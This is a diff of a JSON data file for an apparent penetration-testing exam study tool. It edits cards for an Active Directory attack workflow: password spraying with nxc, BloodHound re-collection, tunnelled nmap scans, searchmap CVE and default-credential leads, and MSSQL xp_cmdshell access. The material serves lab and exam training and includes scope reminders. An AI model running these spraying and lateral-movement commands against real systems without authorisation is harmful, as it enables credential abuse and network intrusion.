-  "description": "The 'New Cred Start' tab lands you here. Every credential — your given starting one AND every one you find later — runs the same short loop before you dig deeper: spray it, feed it to BloodHound, re-check the path to DA. Key point: an ordinary domain user reads MOST of the directory — users, groups, trusts and the ACLs on ordinary objects — but not reliably all of it. Attributes flagged confidential, objects inside restrictively-ACL'd OUs, and some security descriptors stay invisible to a low-privileged account, so an early graph is a partial map rather than the whole truth. Higher privileges improve more than sessions and local admins: they can also expose LAPS and GMSA password readability, confidential attributes and ACLs on protected objects, on top of the HasSession and AdminTo edges that genuinely do require local admin on each host. So re-collect after every privilege gain.",
+  "title": "New cred → re-run: Loot, spray, re-collect, mark owned",
+  "description": "Every credential - the given one and every one you find - runs this loop before you dig deeper. It also changes the answer to almost every check already run as the old identity, so re-run 5 Find next host as the new one.",
   "commands": [
    {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
-    "explanation": "Step 1. The new credential against every assigned host, every protocol, domain AND local pass in one run. (Pwn3d!) marks a host where this account is local admin"
+    "cmd": "",
+    "step": true,
+    "explanation": "Add the credential to Loot (user, secret, type, scope), set it as the Active cred: every command on every card refills with it",
+    "section": "LOOT"
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u user -p 'password' --continue-on-success",
-    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors - the domain pass. (Pwn3d!) marks a host where this account is local admin"
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --pass-pol",
+    "explanation": "Lockout policy BEFORE any spray - threshold and window decide how many guesses per account are safe",
+    "section": "SPRAY",
+    "env": "kali"
    },
    {
-    "cmd": "nxc smb $ALL_IPS -u user -p 'password' --local-auth --continue-on-success",
-    "explanation": "Fallback, the local pass: The SAME spray as a LOCAL account. A credential dumped from a host's SAM or LSA is almost always local, and the domain spray above will miss it entirely",
-    "note": "A $SUBNET sweep reaches your whole assigned range; keep it to the hosts you were given."
+    "cmd": "",
+    "step": true,
+    "explanation": "Spray it across the set - the lines live on the Password spraying card, nxc_plus --spray first, plain nxc as fallback, then the local-auth pass",
+    "section": "SPRAY",
+    "links": [
+     [
+      "v3-ad-5",
+      "Password spraying"
+     ]
+    ]
    },
    {
-    "cmd": "# BloodHound GUI: right-click the new principal > Mark as Owned, then run 'Shortest Path from Owned Principals'",
-    "explanation": "Step 4. Mark the principal owned in the GUI and re-run the shortest path to Domain Admins. No re-collection is needed for this part"
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Re-collect the graph as the new identity - new privileges reveal new edges. -ns $DC_IP because Kali does not use the domain DNS",
+    "section": "BLOODHOUND",
+    "env": "kali"
    }
   ],
   "links": [
@@ -21891,12 +22242,30 @@
   ],
   "alternatives": [
    {
-    "cmd": "bloodhound-python -u user -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
-    "explanation": "Step 3. Re-collect only the session and local-admin edges after you gain admin anywhere - those are the ones a low-privileged account cannot see"
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "explanation": "Only the session and local-admin edges, when the full collection is already in and you want the delta fast",
+    "section": "BLOODHOUND",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "a full collection is already loaded"
    },
    {
-    "cmd": "bloodhound-python -u user -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "Step 2. Collect the graph with this credential. -ns $DC_IP because collection queries the domain, not any single host"
+    "cmd": "",
+    "step": true,
+    "explanation": "BloodHound GUI: right-click the new principal > Mark as Owned, then run 'Shortest Path from Owned Principals' and 'First Degree Local Admin'",
+    "section": "BLOODHOUND",
+    "links": [
+     [
+      "v4-ad-ref-bhqueries",
+      "BloodHound queries"
+     ]
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Re-run 5 Find next host as this identity: shares, LDAP, Kerberos, GPP all answer differently to a different account",
+    "section": "RE-RUN"
    }
   ],
   "seeAlso": [
@@ -21906,203 +22275,8 @@
     "why": "the roast to run when the spray returns nothing"
    }
   ],
-  "priority": 9
- },
- {
-  "id": "v4-ad-12-services",
-  "phase": "AD Set: 5 Find next host",
-  "env": "kali",
-  "kind": "check",
-  "title": "Scan the next host, import it, let searchmap pick the service",
-  "objective": "Know every open port on the next host, have them in Atlas, and have searchmap's default-cred and CVE leads per port, before you pick how to get on it.",
-  "description": "The next host is a new workspace. Scan it through the tunnel, import the XML so its ports light the 7 Service enum and 7 Service exploit tabs, and let searchmap name the default credentials and the known CVE for every version it sees. That tip is where the way in usually is - not an AD trick.",
-  "prereqs": [
-   {
-    "text": "Open ports recorded for each host",
-    "need": "scan"
-   },
-   {
-    "text": "A validated domain credential",
-    "need": "cred"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "nmap -sT -Pn --top-ports 1000 --min-rate 500 $IP -oA scans/top-$IP",
-    "explanation": "Step one, on the new workspace so $IP is the next host: a connect scan because SYN and ping do not cross the Ligolo route. Top ports first - a full sweep through a tunnel takes a long time"
-   },
-   {
-    "cmd": "nmap -sT -Pn -sCV -p '<PORTS>' $IP -oA scans/targeted-$IP",
-    "explanation": "Step two: versions and default scripts on what answered. -oA writes the XML the next two steps need"
-   },
-   {
-    "cmd": "searchmap --xml scans/targeted-$IP.xml --format atlas -o scans/$IP.atlas.json",
-    "explanation": "Step three: the research per port - product, version, top CVE with its searchsploit line, default credentials to try - written as an Atlas import. Then Services panel > Import nmap XML / searchmap, pick that file: the ports and the leads land on this host's chips and open the right tabs"
-   },
-   {
-    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
-    "explanation": "Step four: the credential you hold against every protocol the new host runs. A (Pwn3d!) here means the door card, not the exploit tabs"
-   }
-  ],
-  "expected": "The top-ports scan lists the open ports; the targeted scan names products and versions; searchmap writes scans/<ip>.atlas.json and prints a per-port line with the product, the top CVE and creds: try …; after the import the Services panel shows the ports and the 7 Service enum / 7 Service exploit tabs show only the cards for them.",
-  "interpretation": "The order is scan, import, read, then decide - not exploit the first interesting banner. Searchmap's creds line and its searchsploit line are the two leads that have opened the member server in the challenge labs and the mentor sessions: a default pair on a web console, or a known CVE for the exact version. Try the default pair on every login the host has before anything else. If the credential you hold is accepted by any service (nxc_plus [+] or Pwn3d!), that is a door and the door card on 1 Breach applies to this host; if not, 7 Service exploit with the leads.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Ports imported and searchmap gave a lead - a default credential or a CVE for a version on this host. Record it in Evidence, then go to the exploit tab for that service, default creds first.",
-    "next": "v3-sa-24"
-   },
-   {
-    "set": "done_find",
-    "when": "nxc_plus shows the credential is accepted on this host - that is a door. Record it in Evidence and open it with the door card.",
-    "next": "v4-ad-foothold"
-   },
-   {
-    "set": "done_none",
-    "when": "Scanned, imported, no lead and no door for this credential - COMPLETE for now; this host waits for a credential from the spray or the domain paths.",
-    "next": "v3-ad-newcred-loop"
-   },
-   {
-    "set": "review",
-    "when": "The scan through the tunnel is incomplete or the route drops - check the Ligolo session and come back."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-recon-searchmap",
-    "title": "Research and review the findings",
-    "why": "the searchmap card with every flag"
-   },
-   {
-    "id": "v3-ad-8",
-    "title": "Pivoting with Ligolo-ng",
-    "why": "the route the scan runs through"
-   },
-   {
-    "id": "v6-exp-mssql",
-    "title": "MSSQL exploitation",
-    "why": "the usual AD-set service door"
-   }
-  ],
-  "links": [],
-  "tools": [],
-  "priority": 12,
-  "workflow": true,
-  "alternatives": [
-   {
-    "cmd": "nmap -sT -Pn -p- --min-rate 300 $IP -oA scans/alltcp-$IP",
-    "explanation": "Every port, only once the top-ports pass is imported and being worked - this one runs for a while through a tunnel"
-   },
-   {
-    "cmd": "rustscan.exe -a $IP --ulimit 5000",
-    "explanation": "From the pivot host instead, when the tunnel is slow: rustscan on the Windows box lists the open ports in seconds, then nmap -sCV only those",
-    "env": "windows"
-   },
-   {
-    "cmd": "searchmap --xml scans/targeted-$IP.xml",
-    "explanation": "The same leads on screen without writing the import file"
-   },
-   {
-    "cmd": "nxc mssql $IP -u user -p 'password' -d domain.local",
-    "explanation": "MSSQL with a domain credential is the classic AD-set door: a valid login there is xp_cmdshell, see the MSSQL exploit card on 7 Service exploit"
-   }
-  ]
- },
- {
-  "id": "v4-ad-10-review",
-  "phase": "AD Set: 5 Find next host",
-  "env": "either",
-  "title": "Consolidate findings and decide the next move",
-  "objective": "Stop enumerating. Establish what you actually know, what is still assumed, and what the single best next action is.",
-  "description": "A review gate, not a command. The failure mode this phase exists to prevent is enumerating in circles while an obvious path sits unread in your own notes.",
-  "prereqs": [
-   {
-    "text": "Steps 1–9 either completed or consciously marked not applicable"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "Open the ◈ Findings page and read the AD overview",
-    "explanation": "Hosts, DC, services, validated credentials, accessible resources and outstanding checks in one view"
-   }
-  ],
-  "expected": "A clear statement you can say out loud: which hosts exist, which is the DC, which credentials are validated where, what you can read, and which checks returned nothing.",
-  "interpretation": "Separate confirmed facts from assumptions. \"The credential works on the DC\" is confirmed if you saw a [+]. \"This service account is privileged\" is an assumption until you have read the group membership. Anything unverified either becomes a check you run now, or an assumption you write down and stop relying on. If every check is complete and nothing points forward, go to step 11 for the conditional checks, then step 13.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A specific next action identified, with the evidence behind it recorded. Record it in Evidence."
-   },
-   {
-    "set": "review",
-    "when": "No path forward yet — work step 11, then re-read this page."
-   },
-   {
-    "set": "done_none",
-    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE."
-   }
-  ],
-  "tools": [],
-  "links": [],
-  "scope": "domain",
-  "kind": "check",
-  "priority": 13,
-  "alternatives": [
-   {
-    "cmd": "searchmap --xml scans/targeted-$IP.xml --format atlas -o scans/box.atlas.json",
-    "explanation": "Before any domain trick: every version you saw across the set through searchmap and searchsploit, and default credentials on every login. On the exam the way in is a default or a known CVE far more often than an AD attack - be on point with this, not with the exotic cards"
-   }
-  ],
-  "seeAlso": null
- },
- {
-  "id": "v4-ad-13-reenum",
-  "phase": "AD Set: 5 Find next host",
-  "env": "kali",
-  "title": "Re-enumerate on every new credential or host",
-  "objective": "Treat each new identity as a new starting point and run the workflow again as that identity.",
-  "description": "The step people skip. A second credential does not just unlock one more box — it changes the answer to almost every check you have already run.",
-  "prereqs": [
-   {
-    "text": "A newly obtained credential, hash, ticket or host"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "Add the new credential to Loot, set it active, then re-run 5 Find next host as that identity",
-    "explanation": "Every command on every card refills with the new identity automatically"
-   },
-   {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
-    "explanation": "Re-collect the graph as the new identity — new privileges reveal relationships the first pass could not see"
-   }
-  ],
-  "expected": "Different results from the same commands: shares that were denied now readable, hosts that refused you now answering, new BloodHound edges.",
-  "interpretation": "Re-run in this priority order: credential validation (4), host and admin rights (5), shares (6), then BloodHound (9). Those four change the most with identity. If a new credential reveals nothing new anywhere, record that — it genuinely narrows the remaining options rather than leaving the question open.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Re-enumeration as the new identity produced new access or new findings. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Re-enumerated and the new identity grants nothing further — a complete check."
-   },
-   {
-    "set": "na",
-    "when": "No new credential or host since the last pass. Nothing to do here on this box."
-   },
-   {
-    "set": "review",
-    "when": "The check could not complete - refused, timed out, or the service is bound to localhost. Come back after a foothold, a credential or a tunnel."
-   }
-  ],
-  "tools": [],
-  "links": [],
-  "scope": "domain",
-  "kind": "check",
-  "priority": 14,
-  "seeAlso": null
+  "priority": 11,
+  "workflow": true
  },
  {
   "id": "v3-ad-5",
@@ -27678,8 +27852,9 @@
     "explanation": "Step 1: reread the scan output end to end - the missed port, version or script line is the most common reason a box stalls"
    },
    {
-    "cmd": "Check page source, robots.txt, sitemap.xml, /.git/, /.svn/, /backup/, /.DS_Store",
-    "explanation": "Step 2: the cheap hidden-content checks, each a couple of seconds, that occasionally hand you the whole box"
+    "cmd": "",
+    "explanation": "Check page source, robots.txt, sitemap.xml, /.git/, /.svn/, /backup/, /.DS_Store. Step 2: the cheap hidden-content checks, each a couple of seconds, that occasionally hand you the whole box",
+    "step": true
    },
    {
     "cmd": "Try ALL found credentials on EVERY service (SSH, FTP, SMB, web, RDP, WinRM, database)",
@@ -27907,12 +28082,14 @@
     "explanation": "AD set: confirm you have per-machine proof evidence, because partial credit is awarded per machine and the DC shot does not cover the others"
    },
    {
-    "cmd": "Export report as PDF — open it and verify ALL screenshots render correctly",
-    "explanation": "Open the exported PDF and look at every screenshot - images that render in the editor can export broken or illegible"
+    "cmd": "",
+    "explanation": "Export report as PDF — open it and verify ALL screenshots render correctly. Open the exported PDF and look at every screenshot - images that render in the editor can export broken or illegible",
+    "step": true
    },
    {
-    "cmd": "Upload to https://upload.offsec.com within 24 hours of exam end",
-    "explanation": "Upload to the OffSec portal inside the submission window, which runs from the end of the exam rather than from when you finish writing"
+    "cmd": "",
+    "explanation": "Upload to https://upload.offsec.com within 24 hours of exam end. Upload to the OffSec portal inside the submission window, which runs from the end of the exam rather than from when you finish writing",
+    "step": true
    }
   ],
   "links": [
@@ -28104,9 +28281,10 @@
     "note": "<COMPROMISED_HOST> is a placeholder, not a substitution token."
    },
    {
-    "cmd": "Enumerate shares on EVERY host: smbclient -L //<IP> -U user%password — download ALL readable files",
-    "explanation": "Enumerate and download readable shares on every host - scripts, configs and backups are where passwords sit",
-    "note": "<IP> is a placeholder here. Download into an empty directory and treat the files as untrusted."
+    "cmd": "",
+    "explanation": "Enumerate shares on EVERY host: smbclient -L //<IP> -U user%password — download ALL readable files. Enumerate and download readable shares on every host - scripts, configs and backups are where passwords sit",
+    "note": "<IP> is a placeholder here. Download into an empty directory and treat the files as untrusted.",
+    "step": true
    }
   ],
   "seeAlso": null
